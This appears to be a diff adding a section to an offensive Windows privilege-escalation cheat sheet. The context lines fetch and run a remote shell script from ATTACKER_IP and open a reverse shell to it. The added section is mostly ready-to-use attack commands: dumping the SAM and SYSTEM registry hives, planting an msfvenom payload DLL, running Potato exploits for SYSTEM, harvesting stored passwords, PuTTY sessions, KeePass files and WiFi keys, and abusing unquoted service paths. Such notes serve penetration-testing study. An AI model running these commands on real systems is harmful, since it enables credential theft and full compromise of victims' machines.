@@ -186,3 +186,67 @@ PS> IEX(IWR http://ATTACKER_IP/shell.ps1 -UseBasicParsing)
 # RunasCs for creds-in-hand lateral:
 C:\> RunasCs.exe USER PASS cmd.exe -r ATTACKER_IP:443
 ```
+
+---
+
+## 12. Privilege table & more vectors
+
+### Every exploitable token privilege (`whoami /priv`)
+| Privilege | Abuse |
+|-----------|-------|
+| SeImpersonatePrivilege | Potato family (PrintSpoofer/GodPotato/JuicyPotatoNG) → SYSTEM |
+| SeAssignPrimaryTokenPrivilege | same as above |
+| SeDebugPrivilege | dump/inject LSASS, migrate to SYSTEM process |
+| SeBackupPrivilege | read any file; copy SAM/SYSTEM/NTDS |
+| SeRestorePrivilege | write any file; overwrite a service binary, or UtilMan/sethc |
+| SeTakeOwnershipPrivilege | take ownership of a privileged file/key, then replace |
+| SeLoadDriverPrivilege | load a vulnerable signed driver (BYOVD) |
+| SeManageVolumePrivilege | gain write to C:\ root → DLL plant |
+| SeTcbPrivilege / SeCreateTokenPrivilege | forge a SYSTEM token |
+
+```cmd
+:: SeRestore/SeBackup "sticky keys as SYSTEM" style replace (needs the privilege):
+:: take sethc.exe / Utilman.exe and swap with cmd.exe, trigger at logon screen.
+:: SeBackup grab of the hives:
+reg save HKLM\SAM sam & reg save HKLM\SYSTEM system & reg save HKLM\SECURITY security
+```
+
+### DLL hijacking (worked flow)
+```
+1. Run Procmon, filter: Result is "NAME NOT FOUND" AND Path ends with ".dll"
+2. Find a privileged process loading a missing DLL from a writable/earlier dir.
+3. Build a payload DLL (msfvenom -p windows/x64/exec ... -f dll) named to match.
+4. Drop it, restart the process/service.  (LOLBAS has known-hijackable binaries.)
+```
+
+### More Potato / SYSTEM
+```cmd
+GodPotato -cmd "cmd /c whoami"       :: broad 2012R2–2022
+DeadPotato / EfsPotato / SharpEfsPotato
+PrintSpoofer64.exe -i -c cmd         :: spooler on Win10/2019
+```
+
+### Saved credentials & autologon
+```cmd
+cmdkey /list
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword
+reg query "HKCU\Software\SimonTatham\PuTTY\Sessions" /s
+dir /s /b C:\Users\*\AppData\*\*.kdbx 2>nul
+:: WiFi / RDP
+netsh wlan show profile name="SSID" key=clear
+```
+
+### Privileged local groups
+```
+Backup Operators  -> SeBackup/SeRestore -> grab SAM/SYSTEM/NTDS offline
+Server Operators  -> reconfigure a service to run your payload as SYSTEM
+DnsAdmins         -> load a malicious DLL via dnscmd (needs DNS server)
+Hyper-V Admins / Print Operators / Event Log Readers -> known escalation paths
+```
+
+### Unquoted service path (worked)
+```cmd
+wmic service get name,pathname,startmode | findstr /i "auto" | findstr /i /v "C:\Windows" | findstr /i /v """
+:: path = C:\Program Files\Vuln App\svc.exe  -> if you can write C:\Program Files\Vuln\
+:: drop Vuln.exe (or Program.exe at C:\) and restart the service.
+```
